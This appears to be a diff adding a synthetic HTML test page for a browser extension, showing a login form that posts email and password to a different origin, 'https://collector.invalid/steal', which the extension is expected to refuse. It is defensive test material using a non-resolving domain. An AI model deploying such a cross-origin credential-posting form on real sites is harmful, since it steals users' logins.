@@ -1,0 +1,25 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Form posts elsewhere (synthetic)</title>
+  <link rel="stylesheet" href="demo.css">
+</head>
+<body>
+  <p class="banner">Synthetic demo. Origin: <code id="origin"></code></p>
+  <h1>Login form that submits to another origin</h1>
+  <p>
+    This looks like a login form for this origin, but its <code>action</code> points to a different
+    origin (<code>https://collector.invalid</code>), where an attacker could collect credentials.
+    The extension should refuse. The <code>.invalid</code> TLD never resolves, so nothing leaves the machine.
+  </p>
+  <form method="post" action="https://collector.invalid/steal">
+    <label>Email <input name="username" type="email" autocomplete="username"></label>
+    <label>Password <input name="password" type="password" autocomplete="current-password"></label>
+    <button type="submit">Sign in</button>
+  </form>
+  <div id="result" role="status"></div>
+  <nav><a href="index.html">back</a></nav>
+  <script src="demo.js"></script>
+</body>
+</html>
